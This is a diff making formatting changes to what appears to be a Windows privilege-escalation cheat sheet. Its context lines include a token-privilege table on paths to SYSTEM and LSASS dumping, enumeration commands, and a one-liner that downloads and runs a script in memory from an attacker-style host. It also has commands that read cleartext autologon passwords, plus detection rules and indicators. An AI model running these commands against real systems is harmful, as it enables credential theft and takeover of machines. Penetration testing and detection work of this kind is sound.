@@ -37,7 +37,7 @@ whoami /priv  +  whoami /groups  +  integrity level
 ### Token privilege classification
 
 | Privilege | Why it matters | Path |
-|-----------|----------------|------|
+| -----------|----------------|------|
 | SeImpersonatePrivilege | Impersonate a token from a coerced privileged service | Potato → SYSTEM |
 | SeAssignPrimaryTokenPrivilege | Assign primary token to a new process | Potato / token swap |
 | SeDebugPrivilege | Open any process incl. LSASS, inject, dump | LSASS dump, token theft |
@@ -65,6 +65,7 @@ whoami /priv  +  whoami /groups  +  integrity level
 ## Complete working commands
 
 ### Identity & token
+
 ```powershell
 whoami /all                     # SID, groups, integrity, privileges in one shot
 whoami /priv                    # privilege list — the most important output
@@ -74,6 +75,7 @@ net localgroup administrators                               # local admins
 ```
 
 ### Automated enumeration (choose by AV posture)
+
 ```powershell
 # PrivescCheck — in-memory, lowest footprint, best default choice
 powershell -ep bypass -c "IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended -Report pc_$env:COMPUTERNAME -Format TXT,CSV,HTML"
@@ -92,6 +94,7 @@ powershell -ep bypass -c ". .\PowerUp.ps1; Invoke-AllChecks"
 ```
 
 ### Manual high-value checks (no tool needed)
+
 ```powershell
 # Autologon credentials in cleartext
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
@@ -150,6 +153,7 @@ detection:
   condition: sel
 level: high
 ```
+
 IOCs: known hacktool hashes (winPEAS/Seatbelt/SharpUp); bursts of `reg query`/`accesschk`/`sc query`
 from one user; recursive `findstr cpassword`; reads of `Unattend.xml`/`Winlogon\DefaultPassword`.
 
@@ -163,6 +167,8 @@ from one user; recursive `findstr cpassword`; reads of `Unattend.xml`/`Winlogon\
 - Remove output files (`pc_*.html`, `sb.txt`) and any uploaded tooling on exit.
 
 ## References
+
+
 - itm4n — PrivescCheck and FullPowers (github.com/itm4n)
 - carlospolop — PEASS-ng / winPEAS; GhostPack — Seatbelt, SharpUp, PowerUp
 - swisskyrepo — InternalAllTheThings / PayloadsAllTheThings, Windows Privilege Escalation (2025)
